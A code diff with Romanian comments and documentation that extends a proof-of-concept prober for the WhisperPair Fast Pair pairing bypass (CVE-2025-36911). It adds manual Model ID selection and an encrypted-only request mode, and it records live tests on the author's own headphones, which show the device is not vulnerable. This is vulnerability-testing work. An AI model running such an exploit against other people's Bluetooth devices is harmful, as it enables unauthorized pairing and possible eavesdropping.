@@ -804,6 +804,8 @@ public static class KeyBasedPairingProber
         int maxRetries = 3,
         int responseTimeoutSeconds = 12,
         byte[]? providerPublicKey = null,
+        int? modelId = null,
+        bool encryptedOnly = false,
         CancellationToken ct = default)
     {
         var result = new WhisperPairResult { TargetMac = record.MacAddress };
@@ -915,7 +917,19 @@ public static class KeyBasedPairingProber
             // Model ID-ului citit din caracteristica FE2C1233.
             if (providerPublicKey == null)
             {
-                int? modelId = await TryReadModelIdAsync(charsResult);
+                // Prioritate: Model ID setat manual (--model-id), exact ca pasul
+                // „Set Model ID” din UI-ul harness-ului. Căștile deja împerecheate
+                // nu mai difuzează Model ID-ul de 3 octeți, iar FE2C1233 returnează
+                // 0 octeți prin WinRT, deci citirea automată nu e folosibilă.
+                if (modelId == null)
+                {
+                    modelId = await TryReadModelIdAsync(charsResult);
+                }
+                else
+                {
+                    Console.WriteLine($"  -> [WHISPER-POC] Model ID setat manual: 0x{modelId.Value:X6} ({modelId.Value}).");
+                }
+
                 if (modelId is int id)
                 {
                     var model = FastPairCatalog.Find(LoadCatalog(), id);
@@ -926,8 +940,12 @@ public static class KeyBasedPairingProber
                     }
                     else
                     {
-                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalogul de 25 de modele; rămâne doar modul RAW.");
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalog; rămâne doar modul RAW.");
                     }
+                }
+                else
+                {
+                    Console.WriteLine("  -> [WHISPER-POC] Model ID indisponibil; rămâne doar modul RAW.");
                 }
             }
 
@@ -1018,15 +1036,18 @@ public static class KeyBasedPairingProber
                 if (providerPublicKey != null)
                     strategies.Add(WhisperPairStrategy.EncryptedSpec);
 
-                strategies.AddRange(new[]
+                if (!encryptedOnly || providerPublicKey == null)
                 {
-                    WhisperPairStrategy.RawKbp,
-                    WhisperPairStrategy.Retroactive,
-                    WhisperPairStrategy.Extended,
-                    WhisperPairStrategy.NoFlags,
-                    WhisperPairStrategy.InitiateBondingOnly,
-                    WhisperPairStrategy.RawWithSeeker
-                });
+                    strategies.AddRange(new[]
+                    {
+                        WhisperPairStrategy.RawKbp,
+                        WhisperPairStrategy.Retroactive,
+                        WhisperPairStrategy.Extended,
+                        WhisperPairStrategy.NoFlags,
+                        WhisperPairStrategy.InitiateBondingOnly,
+                        WhisperPairStrategy.RawWithSeeker
+                    });
+                }
 
                 foreach (var strategy in strategies)
                 {
@@ -1077,13 +1098,21 @@ public static class KeyBasedPairingProber
                     result.WriteAccepted = true;
                     result.Attempts.Add($"{strategy}: scriere acceptată");
 
+                    // Harness-ul oficial lasă întregul atac să ruleze 25 s
+                    // (toolkit-server/src/index.ts). Pentru cererea conformă
+                    // specificației folosim aceeași fereastră; variantele RAW au
+                    // arătat deja că nu primesc răspuns, deci așteptăm mai puțin.
+                    int waitSeconds = strategy == WhisperPairStrategy.EncryptedSpec
+                        ? Math.Max(responseTimeoutSeconds, 25)
+                        : responseTimeoutSeconds;
+
                     var responseTask = await Task.WhenAny(
                         pending.Task,
-                        Task.Delay(TimeSpan.FromSeconds(responseTimeoutSeconds), ct));
+                        Task.Delay(TimeSpan.FromSeconds(waitSeconds), ct));
 
                     if (responseTask != pending.Task)
                     {
-                        result.Attempts.Add($"{strategy}: fără răspuns în {responseTimeoutSeconds}s");
+                        result.Attempts.Add($"{strategy}: fără răspuns în {waitSeconds}s");
                         continue;
                     }
 
@@ -1132,19 +1161,35 @@ public static class KeyBasedPairingProber
     {
         var modelChar = charsResult.Characteristics.FirstOrDefault(c =>
             c.Uuid.ToString().Contains("fe2c1233", StringComparison.OrdinalIgnoreCase));
-        if (modelChar == null ||
-            !modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+        if (modelChar == null)
+        {
+            Console.WriteLine("  -> [WHISPER-POC] FE2C1233 lipsește; nu pot citi Model ID-ul.");
             return null;
+        }
+        if (!modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+        {
+            Console.WriteLine($"  -> [WHISPER-POC] FE2C1233 nu suportă Read ({modelChar.CharacteristicProperties}).");
+            return null;
+        }
 
         try
         {
+            Console.WriteLine("  -> [WHISPER-POC] Citesc Model ID din FE2C1233...");
             var read = await modelChar.ReadValueAsync(BluetoothCacheMode.Uncached);
             if (read.Status != GattCommunicationStatus.Success || read.Value == null)
+            {
+                Console.WriteLine($"  -> [WHISPER-POC] Citirea FE2C1233 a eșuat: status={read.Status}, " +
+                                  $"valoare={(read.Value == null ? "null" : "prezentă")}.");
                 return null;
+            }
 
             byte[] data = read.Value.ToArray();
             if (data.Length < 3)
+            {
+                Console.WriteLine($"  -> [WHISPER-POC] FE2C1233 a returnat {data.Length} octeți: " +
+                                  $"{Convert.ToHexString(data)} — prea puțin pentru Model ID.");
                 return null;
+            }
 
             int little = data[0] | (data[1] << 8) | (data[2] << 16);
             int big = (data[0] << 16) | (data[1] << 8) | data[2];
@@ -1425,7 +1470,7 @@ Această secțiune continuă §5.7 și închide două goluri rămase deschise: v
 4. payload-ul scris în `0xFE2C1234` este `ciphertext(16) || cheie publică efemeră X||Y (64)`, total 80 de octeți;
 5. răspunsul Providerului este `AES-128-ECB([0x01][adresa BR/EDR x6][zero x9])`.
 
-Cheia publică Anti-Spoofing nu poate fi ghicită: `Data/fastpair_models.json` conține cele 25 de modele din cache-ul oficial (`toolkit-server/device-info.json`) plus Philips TAT3509 (Model ID `11125027` / `0xA9C123`, cheie obținută live prin `GetObservedDevice`), cu atribuire. Model ID-ul este citit din caracteristica `FE2C1233` (nu din advertising, care s-a dovedit instabil) și este căutat în catalog. Dacă modelul există, strategia `EncryptedSpec` este încercată **prima** — o cerere conformă specificației nu trebuie precedată de variantele RAW, care sunt oricum ignorate de un provider corect.
+Cheia publică Anti-Spoofing nu poate fi ghicită: `Data/fastpair_models.json` conține cele 25 de modele din cache-ul oficial (`toolkit-server/device-info.json`) plus Philips TAT3509 (Model ID `11125027` / `0xA9C123`, cheie obținută live prin `GetObservedDevice`), cu atribuire. Model ID-ul poate fi citit din caracteristica `FE2C1233`, dar pe Windows această caracteristică a returnat 0 octeți (deși advertising-ul era instabil, deci nici acesta nu e o sursă de încredere). De aceea există și `--model-id=<id>` — echivalentul pasului „Set Model ID” din harness — care încarcă direct cheia Anti-Spoofing din catalog pentru Model ID-ul dat. Dacă modelul există, strategia `EncryptedSpec` este încercată **prima** — o cerere conformă specificației nu trebuie precedată de variantele RAW, care sunt oricum ignorate de un provider corect.
 
 **Vectori determiniști** (generați independent cu Python `cryptography`, pentru Beats Solo Buds / Model ID `6980580`):
 
@@ -1458,10 +1503,35 @@ Verificările includ: descoperire pasivă, acces GATT fără pairing, citire nea
 
 ### 6.3 Limitări rămase
 
-- Philips TAT3509 are acum cheia publică în catalog (`11125027` / `0xA9C123`), deci cererea criptată poate fi construită și trimisă. Un rezultat pozitiv mai depinde de starea reală a dispozitivului (pornit, în raza adaptorului, firmware neactualizat) și de rularea explicită `--whisper-poc=2CE2AD64`.
+- Philips TAT3509 are cheia publică în catalog (`11125027` / `0xA9C123`), iar cererea criptată a fost testată live pe 2 decembrie 2026: control pozitiv reușit în pairing mode, rezultat negativ în stările „nu în pairing mode” (detalii în §6.4).
 - Pentru confirmare independentă, harness-ul oficial KU Leuven-COSIC rulează pe Linux/BlueZ (testat pe Raspberry Pi 4, BlueZ 5.82), cu firmware-ul dispozitivului neactualizat după septembrie 2025.
 - Mediul WSL folosit aici nu are adaptor Bluetooth, `hcitool`, Node sau `usbipd-win`, deci harness-ul oficial nu poate rula direct; testele C# rulează pe Windows prin `dotnet.exe`.
 
+
+### 6.4 Teste live cu cererea criptată — 2 decembrie 2026
+
+Cererea `EncryptedSpec` a fost rulată pe Philips TAT3509 (Model ID `11125027`, cheie Anti-Spoofing din catalog), pe Windows, prin `dotnet.exe` apelat din WSL. Comanda de bază:
+
+```text
+--scan=35 --whisper-poc=E2AD64 --model-id=11125027 --whisper-encrypted-only
+```
+
+Filtrul `E2AD64` acoperă ultimii 3 octeți ai adresei BLE, care rămîn constanți cînd dispozitivul își rotește prefixul random. `--whisper-encrypted-only` testează doar cererea conformă specificației, fără variantele RAW sortite eșecului.
+
+| Scenariu | Stare dispozitiv | Rezultat |
+| :--- | :--- | :--- |
+| Control pozitiv | pairing mode, deconectat | **răspuns** pe `FE2C1234`: `D0DE21BB4E726F902422EC231701F950`; adresă BR/EDR `18:9C:2C:E2:AD:64` |
+| Nu în pairing mode | conectat la laptop (BR/EDR) | scriere acceptată, **fără răspuns** în 25 s |
+| Nu în pairing mode | conectat la telefon | scriere acceptată, **fără răspuns** în 25 s (reprodus de două ori) |
+
+**Interpretare.** Controlul pozitiv validează întregul lanț: cei 80 de octeți sînt livrați complet, Providerul derivă aceeași cheie de sesiune, decriptează cererea și răspunde; adresa BR/EDR decriptată coincide cu adresa reală a căștilor. Prin urmare, rezultatele negative din stările „nu în pairing mode” nu sînt cauzate de transport sau de criptografie, ci de faptul că dispozitivul **nu răspunde** la Key-based Pairing cînd nu este în pairing mode.
+
+**Concluzie.** Philips TAT3509 (firmware actual) **respectă predicatul de stare**: nu este vulnerabil la bypass-ul de pairing WhisperPair (CVE-2025-36911) în scenariile testate. `WhisperPairActiveConfirmed` rămîne `false`, iar triajul pasiv rămîne la nivel de `Candidat`, fără confirmare activă. Rezultatul este o constatare negativă validă, nu un eșec al uneltei — spre deosebire de testele RAW din §5.7.
+
+**Limitări.** Rezultatul acoperă firmware-ul curent al acestui exemplar și scenariile de mai sus. Nu exclude:
+- un firmware mai vechi, neactualizat după septembrie 2025;
+- starea „pornit, neconectat, după expirarea ferestrei de pairing”, care poate fi testată separat;
+- atacurile *nonce reuse* și *invalid curve*, care cer pairing mode și au alt criteriu de succes.
 
 ## COD
 
@@ -2981,6 +3051,8 @@ public class ScanOptions
     public bool NoScan { get; private set; }
     public bool ActiveScan { get; private set; }
     public bool WhisperPoc { get; private set; }
+    public int? FastPairModelId { get; private set; }
+    public bool WhisperEncryptedOnly { get; private set; }
     public bool WhisperSelfTest { get; private set; }
     public bool ReportSelfTest { get; private set; }
     public bool Report { get; private set; }
@@ -3047,6 +3119,24 @@ public class ScanOptions
                 string value = a[(a.IndexOf('=') + 1)..].Trim();
                 if (!string.IsNullOrEmpty(value))
                     o.ConnectFilter = value;
+            }
+            else if (lower.StartsWith("--model-id="))
+            {
+                string value = a[(a.IndexOf('=') + 1)..].Trim();
+                bool parsed = value.StartsWith("0x", StringComparison.OrdinalIgnoreCase)
+                    ? int.TryParse(value[2..], System.Globalization.NumberStyles.HexNumber,
+                        System.Globalization.CultureInfo.InvariantCulture, out int mid)
+                    : int.TryParse(value, out mid);
+
+                if (parsed && mid > 0)
+                    o.FastPairModelId = mid;
+                else
+                    result.Errors.Add($"Valoare invalidă pentru --model-id: '{value}'. " +
+                                      "Se așteaptă un Model ID Fast Pair (decimal sau 0xHEX).");
+            }
+            else if (lower is "--whisper-encrypted-only")
+            {
+                o.WhisperEncryptedOnly = true;
             }
             else if (lower is "--connect")
             {
@@ -3141,6 +3231,8 @@ public class ScanOptions
           --connect[=<filtru>]     Ruleaza triajul pasiv (ReconEngine) si salveaza candidatii in recon_targets.json.
           --active-scan            Ruleaza sondarea activa GATT (enumera serviciile, citeste 0x180A si testeaza 0xFE2C) pe tintele conectabile.
           --whisper-poc[=<MAC>]    PoC WhisperPair (CVE-2025-36911): scrie Key-based Pairing si citeste raspunsul. DOAR pe dispozitive proprii; necesita filtru MAC.
+          --model-id=<id>          Seteaza manual Model ID-ul Fast Pair (decimal sau 0xHEX) pentru a incarca cheia Anti-Spoofing din catalog.
+          --whisper-encrypted-only Testeaza doar cererea conforma specificatiei (ECDH + AES), fara variantele RAW.
           --whisper-selftest       Ruleaza testele deterministe (builder/parser/AES) fara hardware Bluetooth.
           --report-selftest        Ruleaza testele deterministe pentru raportul JSON (stari/riscuri/serializare).
           --report[=<fisier>]      Genereaza raportul JSON final (implicit: raport.json) cu stari Pass/Fail/Info si riscuri.
@@ -3560,7 +3652,8 @@ public class Program
                                         + "- se încearcă oricum, conform paperului.");
 
                         WhisperPairResult result = await KeyBasedPairingProber.ExecuteAsync(
-                            target, timeoutSeconds: 15, maxRetries: 3, responseTimeoutSeconds: 12);
+                            target, timeoutSeconds: 15, maxRetries: 3, responseTimeoutSeconds: 12,
+                            modelId: opts.FastPairModelId, encryptedOnly: opts.WhisperEncryptedOnly);
 
                         target.LastScanMode = "Active(WhisperPoc)";
                         if (result.ProviderReplied)
